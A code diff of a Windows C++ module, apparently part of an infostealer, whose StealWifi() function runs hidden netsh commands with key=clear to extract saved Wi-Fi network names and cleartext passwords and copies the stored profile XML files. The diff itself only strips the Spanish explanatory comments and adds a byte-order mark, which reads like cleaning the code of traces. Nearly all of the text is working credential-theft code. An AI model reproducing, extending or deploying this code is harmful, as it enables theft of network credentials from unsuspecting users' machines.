@@ -1,4 +1,4 @@
-#include "wifi.h"
+﻿#include "wifi.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <filesystem>
@@ -49,7 +49,7 @@ static std::string WClean(std::string s) {
     return o;
 }
 
-// Ejecuta un comando oculto y captura stdout (ANSI/OEM -> lo tratamos como bytes, netsh es ASCII).
+
 static std::string WRun(const std::string& cmdline) {
     std::string out;
     SECURITY_ATTRIBUTES sa{};
@@ -67,7 +67,7 @@ static std::string WRun(const std::string& cmdline) {
     si.hStdError = hw;
     si.hStdInput = nullptr;
     std::wstring wcmd = Utf8ToWide(cmdline);
-    // CreateProcessW necesita buffer mutable
+
     std::vector<wchar_t> buf(wcmd.begin(), wcmd.end());
     buf.push_back(0);
     BOOL ok = CreateProcessW(nullptr, buf.data(), nullptr, nullptr, TRUE,
@@ -110,7 +110,7 @@ static void WAddXml(WCtx& c, const std::string& rel, const std::string& full) {
     c.o->found = true;
 }
 
-// "All User Profile : XXX" (EN) / "Perfil de todos los usuarios : XXX" (ES) -> XXX
+
 static void ParseProfiles(const std::string& out, std::vector<std::string>& ssids) {
     size_t i = 0;
     while (i < out.size()) {
@@ -157,7 +157,7 @@ static void ParseDetail(const std::string& out, WifiNet& n) {
                    low.find("clave de seguridad") != std::string::npos ||
                    low.find("contenido de clave") != std::string::npos) {
             std::string v = AfterColon(ln);
-            // "Absent"/"Ausente"/"No presente" -> sin password
+
             std::string vl = WLower(v);
             if (vl == "absent" || vl == "ausente" || vl.find("no presente") != std::string::npos ||
                 vl.find("not present") != std::string::npos) {
@@ -174,7 +174,7 @@ WifiOut StealWifi() {
     WCtx c;
     c.o = &o;
     try {
-        // 1. Lista de perfiles via netsh (funciona sin admin para listar)
+
         std::string sys = WEnv(L"SystemRoot");
         if (sys.empty()) sys = "C:\\Windows";
         std::string lst = WRun("netsh wlan show profiles");
@@ -184,7 +184,7 @@ WifiOut StealWifi() {
             if ((int)o.nets.size() >= kMaxNets) break;
             WifiNet n;
             n.ssid = ssid;
-            // Detalle con key=clear (requiere admin; sin admin igual trae auth/cipher)
+
             std::string det = WRun("netsh wlan show profile name=\"" + ssid + "\" key=clear");
             if (!det.empty()) ParseDetail(det, n);
             o.nets.push_back(n);
@@ -192,7 +192,7 @@ WifiOut StealWifi() {
         }
         o.nnets = (long)o.nets.size();
 
-        // 2. Copia XMLs de perfiles (útil offline aunque la clave vaya cifrada)
+
         std::string base = "C:\\ProgramData\\Microsoft\\Wlansvc\\Profiles\\Interfaces";
         std::error_code ec;
         if (fs::is_directory(base, ec)) {
